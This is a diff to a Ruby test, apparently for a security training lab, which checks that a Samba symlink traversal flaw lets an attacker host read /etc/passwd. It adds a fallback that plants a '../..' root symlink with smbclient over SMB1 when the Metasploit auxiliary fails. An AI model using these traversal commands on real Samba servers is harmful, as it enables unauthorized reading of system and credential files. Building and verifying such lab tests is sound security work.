@@ -45,20 +45,39 @@ class SambaSymlinkTraversalTest < PostProvisionTest
       next unless aux
 
       # Read /etc/passwd through the rootfs symlink planted by the auxiliary.
-      read_result = smbclient_from_attacker(attacker: aux[:attacker], rhost: aux[:rhost], share: share,
-                                            commands: 'get rootfs/etc/passwd -', timeout: 30)
-      passwd_body = read_result[:stdout]
+      read_passwd = lambda do
+        smbclient_from_attacker(attacker: aux[:attacker], rhost: aux[:rhost], share: share,
+                                commands: 'get rootfs/etc/passwd -', timeout: 30)[:stdout]
+      end
+      passwd_body = read_passwd.call
+      route = 'msf auxiliary'
+
+      # Samba >= 4.15 only accepts the UNIX info levels once the client has done
+      # the CIFS UNIX extensions handshake, which msf's Rex SMB1 client never
+      # does, so on Debian 12 the auxiliary stops at STATUS_INVALID_LEVEL. The
+      # vulnerability is the same either way: plant the link with smbclient over
+      # SMB1, whose 'posix' command does the handshake (the student's other route).
+      unless passwd_body.include?('root:')
+        plant = smbclient_from_attacker(attacker: aux[:attacker], rhost: aux[:rhost], share: share,
+                                        extra_args: ['-m', 'NT1', '--option=client min protocol=NT1'],
+                                        commands: 'posix; symlink ../../../../../../../../../.. rootfs',
+                                        timeout: 30)
+        add_evidence('smbclient_posix_symlink', "echo #{Shellwords.escape("#{plant[:cmd]}\n#{plant[:stdout][0..2000]}")}")
+        passwd_body = read_passwd.call
+        route = 'smbclient posix symlink (msf auxiliary could not plant it)'
+      end
       add_evidence('smbclient_passwd', "echo #{Shellwords.escape(passwd_body[0..2000])}")
 
       if passwd_body.include?('root:')
         pass_check('symlink traversal reads /etc/passwd',
-                   "Traversal confirmed: smbclient on #{aux[:attacker]} read /etc/passwd " \
+                   "Traversal confirmed via #{route}: smbclient on #{aux[:attacker]} read /etc/passwd " \
                    "through rootfs symlink on //#{aux[:rhost]}/#{share}",
                    tier: 3)
       else
         fail_check('symlink traversal reads /etc/passwd',
                    "Could not read /etc/passwd through rootfs symlink. " \
-                   "smbclient output: #{passwd_body[0..500]}. See msf_output_samba_symlink_traversal evidence.",
+                   "smbclient output: #{passwd_body[0..500]}. See msf_output_samba_symlink_traversal " \
+                   "and smbclient_posix_symlink evidence.",
                    tier: 3)
       end
     end
